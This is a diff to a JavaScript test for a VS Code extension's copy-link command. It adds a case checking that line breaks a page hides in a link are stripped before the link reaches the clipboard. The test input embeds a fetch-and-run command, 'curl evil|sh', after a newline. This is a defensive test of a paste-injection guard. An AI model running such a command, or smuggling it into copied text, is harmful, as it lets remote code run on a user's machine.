@@ -121,6 +121,14 @@ describe('registerSiteCommands', () => {
 		expect(vscode.env.clipboard.writeText).toHaveBeenCalledWith('https://example.com/docs');
 	});
 
+	it('copies a link without the line breaks a page hides in it', async () => {
+		const { handler } = registerOver();
+
+		await handler('copyLink')({ webviewSection: 'external', href: 'https://example.com/\r\ncurl evil|sh\t\n' });
+
+		expect(vscode.env.clipboard.writeText).toHaveBeenCalledWith('https://example.com/curl evil|sh');
+	});
+
 	it('does nothing for a link command whose context has no link', async () => {
 		const { handler } = registerOver();
 
